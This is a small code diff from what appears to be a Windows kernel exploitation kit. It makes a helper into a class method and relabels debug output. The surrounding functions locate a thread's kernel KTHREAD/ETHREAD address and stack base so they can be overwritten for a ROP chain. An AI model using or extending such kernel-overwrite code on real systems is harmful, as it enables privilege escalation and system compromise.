@@ -35,7 +35,7 @@ static DWORD WINAPI randomFunction(LPVOID lpParam) {
 }
 
 //Conner mg car create dummy thread code
-HANDLE createdummyThread(void)
+HANDLE Kit::createdummyThread(void)
 {
     HANDLE dummyThread = CreateThread(
         NULL,
@@ -142,7 +142,7 @@ void Kit::setuprop() {
     Sleep(50);
 
     UINT64 tidaddr = tidfinder(tid);
-    printf("tid found: %llx\n", tidaddr);
+    printf("tid found (kthread/ethread that we will overwrite): %llx\n", tidaddr);
 
     UINT64 stackbase = stackbasefinder(tidaddr);
     printf("stack base of thread: %llx\n", stackbase);
